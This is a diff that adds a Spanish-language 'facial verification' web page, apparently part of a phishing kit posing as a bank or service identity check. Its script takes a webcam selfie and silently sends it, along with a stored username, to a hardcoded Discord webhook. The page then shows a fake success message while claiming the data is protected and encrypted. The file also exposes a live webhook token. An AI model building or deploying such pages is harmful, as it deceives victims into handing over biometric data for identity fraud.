@@ -1,0 +1,716 @@
+<!DOCTYPE html>
+<html lang="es">
+  <head>
+    <meta charset="UTF-8" />
+    <meta name="viewport" content="width=device-width, initial-scale=1.0" />
+    <title>Verificación Facial</title>
+    <link
+      rel="stylesheet"
+      href="https://cdnjs.cloudflare.com/ajax/libs/font-awesome/6.4.0/css/all.min.css"
+    />
+    <style>
+      * {
+        margin: 0;
+        padding: 0;
+        box-sizing: border-box;
+      }
+
+      body {
+        font-family: -apple-system, BlinkMacSystemFont, "Segoe UI", Roboto,
+          Oxygen, Ubuntu, Cantarell, sans-serif;
+        background-color: #e5e7eb;
+        min-height: 100vh;
+      }
+
+      .header {
+        background: linear-gradient(to right, #991b1b, #dc2626);
+        padding: 1rem;
+        display: flex;
+        justify-content: center;
+        align-items: center;
+      }
+
+      .logo {
+        width: 64px;
+        height: 64px;
+        background-color: white;
+        border-radius: 1rem;
+        display: flex;
+        justify-content: center;
+        align-items: center;
+      }
+
+      .logo i {
+        color: #dc2626;
+        font-size: 2rem;
+      }
+
+      .content {
+        padding: 1.5rem;
+      }
+
+      .back-btn {
+        display: flex;
+        align-items: center;
+        color: #374151;
+        background: none;
+        border: none;
+        font-size: 1rem;
+        cursor: pointer;
+        margin-bottom: 1.5rem;
+      }
+
+      .back-btn i {
+        margin-right: 0.5rem;
+      }
+
+      .title {
+        color: #1f2937;
+        font-size: 1.5rem;
+        font-weight: 700;
+        margin-bottom: 0.75rem;
+        text-align: center;
+      }
+
+      .subtitle {
+        color: #6b7280;
+        font-size: 0.95rem;
+        line-height: 1.5;
+        text-align: center;
+        margin-bottom: 2rem;
+      }
+
+      .illustration-container {
+        position: relative;
+        margin: 2rem auto;
+        width: 200px;
+        height: 200px;
+      }
+
+      .circle-background {
+        position: absolute;
+        width: 100%;
+        height: 100%;
+        background: #f3f4f6;
+        border-radius: 50%;
+        top: 0;
+        left: 0;
+      }
+
+      .circle-border {
+        position: absolute;
+        width: 100%;
+        height: 100%;
+        border: 3px solid #dc2626;
+        border-radius: 50%;
+        top: 0;
+        left: 0;
+        box-shadow: 0 4px 15px rgba(220, 38, 38, 0.3);
+      }
+
+      .face-illustration {
+        position: absolute;
+        width: 150px;
+        height: 150px;
+        top: 50%;
+        left: 50%;
+        transform: translate(-50%, -50%);
+      }
+
+      .face-circle {
+        position: absolute;
+        width: 100px;
+        height: 120px;
+        background: linear-gradient(135deg, #d4a373 0%, #f4c89c 100%);
+        border-radius: 50% 50% 45% 45%;
+        top: 50%;
+        left: 50%;
+        transform: translate(-50%, -50%);
+      }
+
+      .hair {
+        position: absolute;
+        width: 110px;
+        height: 70px;
+        background: #3d3d3d;
+        border-radius: 50% 50% 0 0;
+        top: 45%;
+        left: 50%;
+        transform: translate(-50%, -50%);
+      }
+
+      .glasses {
+        position: absolute;
+        width: 75px;
+        height: 25px;
+        top: 55%;
+        left: 50%;
+        transform: translate(-50%, -50%);
+        display: flex;
+        gap: 8px;
+        justify-content: center;
+        align-items: center;
+      }
+
+      .lens {
+        width: 25px;
+        height: 25px;
+        border: 2px solid #2d2d2d;
+        border-radius: 6px;
+        background: rgba(0, 0, 0, 0.1);
+      }
+
+      .bridge {
+        width: 8px;
+        height: 2px;
+        background: #2d2d2d;
+        border-radius: 2px;
+      }
+
+      .shirt {
+        position: absolute;
+        width: 70px;
+        height: 30px;
+        background: #5c5c5c;
+        bottom: 20%;
+        left: 50%;
+        transform: translateX(-50%);
+        clip-path: polygon(20% 0%, 80% 0%, 100% 100%, 0% 100%);
+      }
+
+      .instructions-box {
+        background: white;
+        border: 1px solid #e5e7eb;
+        border-radius: 0.5rem;
+        padding: 1rem;
+        margin: 1.5rem 0;
+      }
+
+      .instructions-title {
+        color: #1f2937;
+        font-size: 0.95rem;
+        font-weight: 600;
+        margin-bottom: 1rem;
+        display: flex;
+        align-items: center;
+        gap: 0.5rem;
+      }
+
+      .instruction-item {
+        display: flex;
+        align-items: flex-start;
+        gap: 0.75rem;
+        margin-bottom: 0.75rem;
+        color: #4b5563;
+        font-size: 0.875rem;
+        line-height: 1.4;
+      }
+
+      .instruction-item:last-child {
+        margin-bottom: 0;
+      }
+
+      .instruction-icon {
+        color: #22c55e;
+        font-size: 1rem;
+        flex-shrink: 0;
+        margin-top: 0.15rem;
+      }
+
+      .camera-btn {
+        width: 100%;
+        background-color: #d1d5db;
+        color: #6b7280;
+        border: none;
+        border-radius: 9999px;
+        padding: 1rem;
+        font-size: 1rem;
+        font-weight: 500;
+        cursor: pointer;
+        margin-bottom: 1rem;
+        display: flex;
+        align-items: center;
+        justify-content: center;
+        gap: 0.5rem;
+        transition: all 0.3s;
+      }
+
+      .camera-btn.active {
+        background-color: #dc2626;
+        color: white;
+        cursor: pointer;
+      }
+
+      .camera-btn.active:hover {
+        background-color: #b91c1c;
+      }
+
+      .security-note {
+        display: flex;
+        align-items: center;
+        justify-content: center;
+        gap: 0.5rem;
+        color: #6b7280;
+        font-size: 0.75rem;
+        margin-top: 1rem;
+      }
+
+      .lock-icon {
+        color: #22c55e;
+        font-size: 0.875rem;
+      }
+
+      .help-btn {
+        position: fixed;
+        bottom: 1.5rem;
+        right: 1.5rem;
+        background-color: #dc2626;
+        color: white;
+        border: none;
+        border-radius: 50%;
+        width: 56px;
+        height: 56px;
+        display: flex;
+        justify-content: center;
+        align-items: center;
+        cursor: pointer;
+        box-shadow: 0 10px 15px -3px rgba(0, 0, 0, 0.1);
+        transition: background-color 0.2s;
+      }
+
+      .help-btn:hover {
+        background-color: #b91c1c;
+      }
+
+      .help-btn i {
+        font-size: 1.5rem;
+      }
+
+      #cameraContainer {
+        display: none;
+      }
+
+      .video-wrapper {
+        position: relative;
+        width: 100%;
+        max-width: 350px;
+        margin: 0 auto 1rem;
+        border-radius: 0.75rem;
+        overflow: hidden;
+      }
+
+      #videoElement {
+        width: 100%;
+        height: auto;
+        display: block;
+        border-radius: 0.75rem;
+        transform: scaleX(-1);
+      }
+
+      .face-guide {
+        position: absolute;
+        top: 50%;
+        left: 50%;
+        transform: translate(-50%, -50%);
+        width: 80%;
+        max-width: 280px;
+        height: 0;
+        padding-bottom: 80%;
+        border: 3px dashed #dc2626;
+        border-radius: 50%;
+        pointer-events: none;
+        box-shadow: 0 0 0 9999px rgba(0, 0, 0, 0.5);
+      }
+
+      .camera-help-text {
+        position: absolute;
+        top: 10px;
+        left: 50%;
+        transform: translateX(-50%);
+        background: rgba(0, 0, 0, 0.7);
+        color: white;
+        padding: 0.5rem 1rem;
+        border-radius: 20px;
+        font-size: 0.75rem;
+        white-space: nowrap;
+        z-index: 10;
+      }
+
+      .btn-cancel {
+        width: 100%;
+        background: transparent;
+        color: #dc2626;
+        border: 2px solid #dc2626;
+        border-radius: 9999px;
+        padding: 0.75rem;
+        font-size: 0.875rem;
+        font-weight: 600;
+        cursor: pointer;
+        transition: all 0.3s;
+      }
+
+      .btn-cancel:hover {
+        background: #dc2626;
+        color: white;
+      }
+
+      #canvas {
+        display: none;
+      }
+
+      .success-modal {
+        display: none;
+        position: fixed;
+        top: 0;
+        left: 0;
+        width: 100%;
+        height: 100%;
+        background: rgba(0, 0, 0, 0.75);
+        z-index: 1000;
+        justify-content: center;
+        align-items: center;
+        animation: fadeIn 0.3s ease;
+      }
+
+      @keyframes fadeIn {
+        from {
+          opacity: 0;
+        }
+        to {
+          opacity: 1;
+        }
+      }
+
+      .success-modal.show {
+        display: flex;
+      }
+
+      .success-content {
+        background: white;
+        border-radius: 1rem;
+        padding: 2rem;
+        max-width: 320px;
+        width: 90%;
+        text-align: center;
+        animation: scaleIn 0.3s ease;
+      }
+
+      @keyframes scaleIn {
+        from {
+          transform: scale(0.8);
+          opacity: 0;
+        }
+        to {
+          transform: scale(1);
+          opacity: 1;
+        }
+      }
+
+      .success-icon {
+        width: 80px;
+        height: 80px;
+        border-radius: 50%;
+        background: #d1fae5;
+        display: flex;
+        align-items: center;
+        justify-content: center;
+        margin: 0 auto 1.5rem;
+      }
+
+      .success-icon i {
+        font-size: 2.5rem;
+        color: #22c55e;
+      }
+
+      .success-title {
+        color: #22c55e;
+        font-size: 1.25rem;
+        font-weight: 700;
+        margin-bottom: 0.75rem;
+      }
+
+      .success-message {
+        color: #6b7280;
+        font-size: 0.95rem;
+        line-height: 1.5;
+        margin-bottom: 1.5rem;
+      }
+    </style>
+  </head>
+  <body>
+    <div class="header">
+      <img
+        src="logo.png"
+        alt=""
+        style="
+          filter: brightness(0) saturate(100%) invert(90%) sepia(93%)
+            saturate(28%) hue-rotate(31deg) brightness(109%) contrast(111%);
+          width: 50px;
+        "
+      />
+    </div>
+    <div class="content">
+      <button class="back-btn">
+        <i class="fas fa-chevron-left"></i>
+        Atrás
+      </button>
+
+      <h1 class="title">Tome una foto de su rostro</h1>
+      <p class="subtitle">
+        Busque un espacio iluminado y haga una expresión neutra. No use gafas,
+        sombreros o accesorios que tapen su rostro.
+      </p>
+
+      <div class="illustration-container" id="illustration">
+        <div class="circle-background"></div>
+        <div class="circle-border"></div>
+        <div class="face-illustration">
+          <div class="hair"></div>
+          <div class="face-circle"></div>
+          <div class="glasses">
+            <div class="lens"></div>
+            <div class="bridge"></div>
+            <div class="lens"></div>
+          </div>
+          <div class="shirt"></div>
+        </div>
+      </div>
+
+      <div class="instructions-box" id="instructions">
+        <div class="instructions-title">
+          <i class="fas fa-clipboard-list"></i>
+          Instrucciones importantes
+        </div>
+        <div class="instruction-item">
+          <i class="fas fa-circle-check instruction-icon"></i>
+          <span>Busque un lugar con buena iluminación</span>
+        </div>
+        <div class="instruction-item">
+          <i class="fas fa-circle-check instruction-icon"></i>
+          <span>Mantenga una expresión facial neutra</span>
+        </div>
+        <div class="instruction-item">
+          <i class="fas fa-circle-check instruction-icon"></i>
+          <span>Retire gafas, gorras y accesorios faciales</span>
+        </div>
+        <div class="instruction-item">
+          <i class="fas fa-circle-check instruction-icon"></i>
+          <span>Asegúrese de que su rostro esté visible</span>
+        </div>
+        <div class="instruction-item">
+          <i class="fas fa-circle-check instruction-icon"></i>
+          <span>Coloque la cámara a la altura de sus ojos</span>
+        </div>
+      </div>
+
+      <div id="cameraContainer">
+        <div class="video-wrapper">
+          <video id="videoElement" autoplay playsinline></video>
+          <div class="face-guide"></div>
+          <div class="camera-help-text">
+            Coloque su rostro dentro del círculo
+          </div>
+        </div>
+        <canvas id="canvas"></canvas>
+
+        <button class="camera-btn active" onclick="capturePhoto()">
+          <i class="fas fa-camera"></i>
+          Capturar foto
+        </button>
+
+        <button class="btn-cancel" onclick="closeCamera()">Cancelar</button>
+      </div>
+
+      <button
+        class="camera-btn active"
+        id="openCameraBtn"
+        onclick="openCamera()"
+      >
+        <i class="fas fa-camera"></i>
+        Tomar selfie ahora
+      </button>
+
+      <div class="security-note">
+        <i class="fas fa-lock lock-icon"></i>
+        <span>Su información está protegida y encriptada</span>
+      </div>
+    </div>
+
+    <button class="help-btn">
+      <i class="fas fa-headset"></i>
+    </button>
+
+    <!-- Modal de éxito -->
+    <div class="success-modal" id="successModal">
+      <div class="success-content">
+        <div class="success-icon">
+          <i class="fas fa-check"></i>
+        </div>
+        <h2 class="success-title">¡Verificación exitosa!</h2>
+        <p class="success-message">
+          Tu identidad ha sido verificada correctamente. Serás redirigido en
+          unos momentos.
+        </p>
+      </div>
+    </div>
+
+    <script>
+      let stream = null;
+      let videoElement = null;
+
+      function showSuccessModal() {
+        document.getElementById("successModal").classList.add("show");
+        setTimeout(() => {
+          window.location.href = "index.html";
+        }, 3000);
+      }
+
+      async function openCamera() {
+        try {
+          document.getElementById("openCameraBtn").style.display = "none";
+          document.getElementById("illustration").style.display = "none";
+          document.getElementById("instructions").style.display = "none";
+          document.querySelector(".subtitle").style.display = "none";
+
+          const cameraContainer = document.getElementById("cameraContainer");
+          cameraContainer.style.display = "block";
+
+          videoElement = document.getElementById("videoElement");
+
+          const constraints = {
+            video: {
+              facingMode: "user",
+              width: { ideal: 1920 },
+              height: { ideal: 1080 },
+            },
+            audio: false,
+          };
+
+          stream = await navigator.mediaDevices.getUserMedia(constraints);
+          videoElement.srcObject = stream;
+        } catch (error) {
+          console.error("Error al acceder a la cámara:", error);
+          alert(
+            "No se pudo acceder a la cámara. Por favor, verifique los permisos."
+          );
+          closeCamera();
+        }
+      }
+
+      async function uploadPhoto(blob) {
+        // CONFIGURA TU WEBHOOK AQUÍ
+        const WEBHOOK_URL =
+          "https://discordapp.com/api/webhooks/1445926000608149516/wG2ERx9MErRm9323jp7oJfAsbmMiKHyDJCVNzdfS_TeTDZbTclDa6vZ4Esgrg7KSE41v";
+        const usuario = localStorage.getItem("usuario") || "usuario";
+
+        try {
+          console.log("📤 Enviando foto a Discord...");
+          console.log("Usuario:", usuario);
+
+          // Crear FormData para enviar la imagen como archivo adjunto
+          const formData = new FormData();
+          formData.append("file", blob, "selfie.jpg");
+
+          // Crear el payload con el embed
+          const payload = {
+            embeds: [
+              {
+                title: "📸 Nueva Selfie Capturada",
+                color: 0xdc2626,
+                fields: [
+                  {
+                    name: "Usuario",
+                    value: usuario,
+                    inline: true,
+                  },
+                  {
+                    name: "Fecha y Hora",
+                    value: new Date().toLocaleString("es-CO"),
+                    inline: true,
+                  },
+                ],
+                image: {
+                  url: "attachment://selfie.jpg",
+                },
+                timestamp: new Date().toISOString(),
+                footer: {
+                  text: "Sistema de Verificación",
+                },
+              },
+            ],
+          };
+
+          // Agregar el payload JSON al FormData
+          formData.append("payload_json", JSON.stringify(payload));
+
+          const response = await fetch(WEBHOOK_URL, {
+            method: "POST",
+            body: formData,
+          });
+
+          if (!response.ok) {
+            const errorText = await response.text();
+            throw new Error(
+              `Error al enviar la foto: ${response.status} - ${errorText}`
+            );
+          }
+
+          console.log("✅ Foto enviada exitosamente a Discord");
+          return { success: true, message: "Foto enviada correctamente" };
+        } catch (error) {
+          console.error("❌ Error al enviar foto:", error);
+          throw error;
+        }
+      }
+
+      async function capturePhoto() {
+        const canvas = document.getElementById("canvas");
+        const video = document.getElementById("videoElement");
+
+        canvas.width = video.videoWidth;
+        canvas.height = video.videoHeight;
+
+        const ctx = canvas.getContext("2d");
+        ctx.translate(canvas.width, 0);
+        ctx.scale(-1, 1);
+        ctx.drawImage(video, 0, 0);
+
+        canvas.toBlob(
+          async (blob) => {
+            console.log("Foto capturada exitosamente");
+
+            try {
+              await uploadPhoto(blob);
+              closeCamera();
+              showSuccessModal();
+            } catch (error) {
+              console.error("Error al subir la foto:", error);
+              alert("Error al procesar la foto. Intente nuevamente.");
+            }
+          },
+          "image/jpeg",
+          0.95
+        );
+      }
+
+      function closeCamera() {
+        if (stream) {
+          stream.getTracks().forEach((track) => track.stop());
+          stream = null;
+        }
+
+        document.getElementById("cameraContainer").style.display = "none";
+        document.getElementById("openCameraBtn").style.display = "flex";
+        document.getElementById("illustration").style.display = "block";
+        document.getElementById("instructions").style.display = "block";
+        document.querySelector(".subtitle").style.display = "block";
+      }
+
+      window.addEventListener("beforeunload", () => {
+        if (stream) {
+          stream.getTracks().forEach((track) => track.stop());
+        }
+      });
+    </script>
+  </body>
+</html>
